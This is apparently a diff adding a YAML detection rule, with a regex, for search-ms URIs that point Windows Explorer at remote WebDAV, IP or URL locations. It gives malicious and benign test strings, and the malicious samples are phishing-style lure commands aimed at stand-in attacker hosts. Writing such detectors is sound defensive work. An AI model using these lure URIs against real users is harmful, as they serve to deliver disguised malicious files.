@@ -1,0 +1,21 @@
+name: medium-50-search-ms-remote-location
+severity: medium
+description: >
+  Detects search-ms or search URIs whose location points at a WebDAV share, raw IP share or URL.
+  Opens an Explorer search window over attacker-hosted files, often shortcuts or scripts made to look like documents.
+
+pattern: |
+  (?i)(\bsearch(-ms)?:[^"'\n]*location:\s*((\\\\|%5c%5c)([^\\%\s"']*@(ssl|\d+)|\d{1,3}(\.\d{1,3}){3})|https?:|//))
+
+malicious:
+  - 'explorer "search-ms:query=invoice&crumb=location:\\203.0.113.25@8080\share&displayname=Downloads"'
+  - "search-ms:query=Verify&crumb=location:%5C%5Cfile-host.trycloudflare.com@SSL%5CDavWWWRoot&displayname=Security%20Check"
+  - 'search:query=update&crumb=location:\\files.evil.example@SSL\DavWWWRoot\'
+  - 'explorer.exe "search-ms:displayname=Fix&crumb=location:https://evil.example/dav"'
+  - 'cmd /c start "" "search-ms:query=*.lnk&crumb=location:%5c%5c198.51.100.40%5cpub"'
+
+benign:
+  - 'explorer.exe "search-ms:query=log&crumb=location:C:\Windows"'
+  - "search-ms:query=budget&crumb=location:%5C%5Cfileserver%5Cfinance"
+  - "search-ms:query=report.docx"
+  - "research: query location: the library"
